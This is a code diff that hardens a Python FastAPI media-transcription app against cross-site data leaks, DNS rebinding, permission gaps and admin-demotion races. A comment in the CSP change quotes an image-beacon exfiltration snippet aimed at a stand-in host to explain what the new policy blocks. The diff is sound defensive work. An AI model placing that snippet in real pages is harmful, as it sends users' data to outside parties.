@@ -2320,18 +2320,19 @@ app.add_middleware(_TetoDeCorpo)
 # middleware registrado é o mais externo, então estes cabeçalhos valem também
 # para as respostas 401/403/421 que o porteiro devolve sozinho.
 # CSP do app inteiro (as telas de conta e de login têm a delas, mais fechada).
-# Fecha só PARTE da saída: um script injetado em qualquer tela (onde aparece
-# texto de transcrição, nome de mídia, legenda) age com a sessão inteira — o
-# wt_csrf é legível pelo JS de propósito —, e connect-src/form-action barram o
-# fetch/XHR/WebSocket/beacon e o <form> para outro host. NÃO barram tudo: sem
-# default-src/img-src, `new Image().src = 'https://outro/?d=…'` ainda leva o
-# que o script leu, e navegar a aba (`location.href = …`) nenhuma CSP impede.
-# Isto é defesa em profundidade, não contenção: o que segura XSS aqui é o
-# escape na saída. script/style/img continuam livres porque o layout usa
-# onclick/style inline em dezenas de lugares, a referência da API carrega o
-# Swagger de CDN e as miniaturas vêm de fora — fechar img-src (e script-src
-# sem 'unsafe-inline', como o GC) exige medir tela por tela antes.
-_CSP_GLOBAL = ("connect-src 'self'; object-src 'none'; base-uri 'none'; "
+# D6, medido tela por tela no navegador (22 telas, 2026-10-19): NADA é carregado de fora —
+# scripts, estilos e fontes são locais, e toda imagem/vídeo dinâmico passa pelo próprio
+# servidor (/api/social/thumb e /media, frames e capas da Biblioteca, assets do carrossel);
+# fora disso só data: (QR do 2FA) e blob: (fotos e áudio escolhidos antes do envio, downloads
+# gerados no navegador). Então default-src e img-src fecham em 'self': um script injetado não
+# leva mais dados por `new Image().src = 'https://outro/?d=…'`. 'unsafe-inline' em script e
+# style continua porque o layout usa onclick/style inline em dezenas de lugares; o que segura
+# XSS é o escape na saída. Navegar a aba (`location.href`) nenhuma CSP impede. A referência
+# da API (/api/v1/docs) e as prévias têm a CSP delas.
+_CSP_GLOBAL = ("default-src 'self'; script-src 'self' 'unsafe-inline'; "
+               "style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; "
+               "media-src 'self' blob:; font-src 'self' data:; connect-src 'self'; "
+               "frame-src 'self'; worker-src 'self' blob:; object-src 'none'; base-uri 'none'; "
                "form-action 'self'; frame-ancestors 'self'")
 
 @app.middleware("http")
@@ -3810,6 +3811,7 @@ async def api_transcribe(
 
     # Validate/normalize destination folder (auto-create ancestors so the tree shows it)
     folder = _validate_folder_name(folder) if folder else ""
+    _pasta_nova_exige_modulo(request, folder)
     _ensure_folder_tree(folder)
 
     # Stream the upload to disk in chunks (never buffer the whole file in RAM)
@@ -4880,6 +4882,7 @@ async def api_transcribe_url(
     url = _validate_media_url(url)   # SSRF + scheme guard (finding #10)
     _assert_task_capacity(1)
     folder = _validate_folder_name(folder) if folder else ""
+    _pasta_nova_exige_modulo(request, folder)
     _ensure_folder_tree(folder)
 
     return _kickoff_url_transcription(url, model, language, task,
@@ -4938,7 +4941,14 @@ async def api_transcribe_batch(
     do_transcribe = transcribe == "true"
     if do_transcribe:
         folder = _validate_folder_name(folder) if folder else ""
+        _pasta_nova_exige_modulo(request, folder)
         _ensure_folder_tree(folder)
+    elif not _is_admin(request):
+        # "Só baixar" em lote é o /api/yt-download-only para até 150 links: mesma regra D5
+        # (basta um dos módulos que baixam para o Repositório de Mídia).
+        tem = set(getattr(request.state, "modulos", None) or ())
+        if not ({"biblioteca", "transcricoes", "download"} & tem):
+            raise HTTPException(403, "Você não tem acesso ao módulo Repositório de Mídia.")
 
     do_filter = filter_fillers == "true"
     new_vis = _visibility_for_new(request)
@@ -5733,12 +5743,15 @@ def _run_download_only(task_id: str, url: str, media_type: str, quality: str,
         # achou vídeo. Quem escolheu "vídeo" na mão recebe o erro — não
         # queremos entregar em silêncio algo diferente do que foi pedido.
         if tipo_era_auto and not is_image and _erro_sugere_imagem(e):
+            # A visibilidade ATUAL da provisória, não a do início do pedido: o admin pode ter
+            # tornado o item privado enquanto o yt-dlp tentava (os outros finais leem assim).
+            vis_atual = _visibility_for_file(filename)
             _remove_media_entry(filename)
             _set_task(task_id, detected_type="image")
             return _run_download_only(
                 task_id, url, "image", quality, subtitles=subtitles, sub_langs=sub_langs,
                 auto_subs=auto_subs, thumbnail=thumbnail, metadata=metadata,
-                audio_lang=audio_lang, existing_filename=None, visibility=visibility,
+                audio_lang=audio_lang, existing_filename=None, visibility=vis_atual,
                 container=container, audio_format=audio_format, resuming=False,
                 folder=folder, group=group, group_name=group_name,
                 group_index=group_index)
@@ -6047,6 +6060,21 @@ def _save_folders_paths(paths: list[str]):
     # Deduplicate + sort for determinism, inside the caller's lock context
     paths = sorted(set(paths))
     _atomic_write_json(FOLDERS_FILE, paths)
+
+def _pasta_nova_exige_modulo(request: Request, folder: str) -> None:
+    """Criar pasta é ação de Transcrições ou Repositório de Mídia (a mesma regra do
+    /api/folders/create no porteiro). As rotas de transcrever recebem `folder` e criavam a
+    pasta e os ancestrais para qualquer conta; pasta que já existe continua valendo para
+    todos (é só o destino do item)."""
+    if not folder or _is_admin(request):
+        return
+    if folder in set(_load_folders_paths()):
+        return
+    tem = getattr(request.state, "modulos", None) or frozenset()
+    if not ({"transcricoes", "biblioteca"} & set(tem)):
+        raise HTTPException(403, "Você não tem acesso ao módulo Transcrições: escolha uma pasta "
+                                 "que já existe ou deixe na raiz.")
+
 
 def _ensure_folder_tree(folder: str) -> None:
     """Persist `folder` and all its ancestors into folders.json so the sidebar
@@ -7167,12 +7195,16 @@ def _carousel_validate_url(url):
         raise ValueError(str(e.detail)) from None
 
 
-def _carousel_load_transcript(filename):
-    """Texto de uma transcrição que já está na Biblioteca."""
+def _carousel_load_transcript(filename, user=None):
+    """Texto de uma transcrição que já está na Biblioteca. Com `user` (o papel de quem pediu),
+    a equipe só lê o que AINDA é público: a rota confere no pedido, mas o job lê depois, e o
+    admin pode ter tornado o item privado nesse meio."""
     try:
         _safe_filename(filename)
     except HTTPException as e:
         raise ValueError(str(e.detail)) from None
+    if user is not None and user != auth.ROLE_ADMIN and _visibility_for_file(filename) != VIS_PUBLIC:
+        raise ValueError("Transcrição não encontrada na biblioteca.")
     texto = ((_load_result_files(filename) or {}).get("text") or "").strip()
     if not texto:
         raise ValueError("Transcrição não encontrada na biblioteca.")
@@ -8959,6 +8991,17 @@ def _rt_owner(request: Request) -> str:
     return _role_of(request)      # sem conta (não acontece: /api/roteiros recusa chave de API)
 
 
+# Roteiros da época da senha compartilhada criados pela equipe (dono "public"): a equipe
+# continua vendo e mexendo neles, como antes (decisão do usuário); os novos são por pessoa.
+_RT_DONO_EQUIPE_ANTIGO = auth.ROLE_PUBLIC
+
+
+def _rt_pode_ver(c: dict, request: Request) -> bool:
+    if _role_of(request) == auth.ROLE_ADMIN:
+        return True
+    return c["owner"] in (_rt_owner(request), _RT_DONO_EQUIPE_ANTIGO)
+
+
 def _rt_owner_label(owner: str) -> str:
     if owner.startswith("u:"):
         try:
@@ -8974,7 +9017,7 @@ def _rt_owner_label(owner: str) -> str:
 def _rt_conv_or_404(cid: int, request: Request) -> dict:
     role = _role_of(request)
     c = roteiros_repo.get_conversa(cid)
-    if c is None or (role != auth.ROLE_ADMIN and c["owner"] != _rt_owner(request)):
+    if c is None or not _rt_pode_ver(c, request):
         raise HTTPException(404, "Roteiro não encontrado.")
     return c
 
@@ -9118,10 +9161,10 @@ async def api_rt_bootstrap(request: Request):
 
     def _ler():
         met = roteiros_metodo.status()
-        conversas = roteiros_repo.list_conversas(None if admin else dono)
-        for c in conversas:          # o admin vê de quem é cada roteiro
+        conversas = roteiros_repo.list_conversas(None if admin else (dono, _RT_DONO_EQUIPE_ANTIGO))
+        for c in conversas:          # de quem é cada roteiro (a equipe vê só "Você" ou "Equipe")
             c["owner_label"] = "Você" if c["owner"] == dono else (
-                _rt_owner_label(c["owner"]) if admin else "")
+                _rt_owner_label(c["owner"]) if admin or c["owner"] == _RT_DONO_EQUIPE_ANTIGO else "")
         return {
             "role": "admin" if admin else "public",
             "conversas": conversas,
@@ -9379,6 +9422,21 @@ _api_jobs_loaded = False
 _api_task_index: dict = {}      # task_id -> job_id (só jobs ainda não notificados)
 
 webhooks.url_validator = lambda u: _validate_webhook_url(u)
+
+
+def _webhook_post_sem_rebinding(url, body, headers, timeout):
+    """A URL do webhook é validada (IP público) e depois o `requests` resolve o nome DE NOVO
+    ao conectar: um domínio com TTL 0 trocava para 127.0.0.1 ou 169.254.169.254 nesse meio
+    (DNS rebinding). Com a trava desta thread, a resolução da conexão também recusa endereço
+    interno. O modo de desenvolvimento (WHISPER_WEBHOOK_ALLOW_INSECURE_LOCAL=1, que deixa
+    mandar para localhost) fica de fora, de propósito."""
+    if _insecure_local_on():
+        return webhooks._default_post(url, body, headers, timeout)
+    with _block_internal_egress():
+        return webhooks._default_post(url, body, headers, timeout)
+
+
+webhooks.post_fn = _webhook_post_sem_rebinding
 
 def _api_jobs_load_locked() -> None:
     global _api_jobs_loaded
@@ -10282,6 +10340,14 @@ async def api_integracoes_chaves_criar(request: Request, name: str = Form(...),
                                         created_by_label=(quem.nome or quem.email) if quem is not None else "")
     except ValueError as exc:
         raise HTTPException(400, str(exc))
+    # D1, corrida: o porteiro viu a pessoa como admin no começo do pedido; se outro admin a
+    # rebaixou ou desativou nesse meio, a revogação dela já rodou e não pegaria esta chave.
+    # Relido do banco DEPOIS de gravar, ou a chave fica valendo por alguém que não é mais admin.
+    if quem is not None:
+        atual = await run_in_threadpool(contas_usuarios.obter, quem.id)
+        if atual is None or not atual.is_admin or not atual.ativo:
+            apikeys.revoke(rec["id"])
+            raise HTTPException(403, "Você não é mais administrador: a chave não foi criada.")
     await _auditar_integracao(request, f"Criou a chave de API \u201c{rec.get('name')}\u201d "
                                        f"({rec.get('prefix')})")
     return JSONResponse({"key": chave, "record": rec}, headers=_NO_STORE)
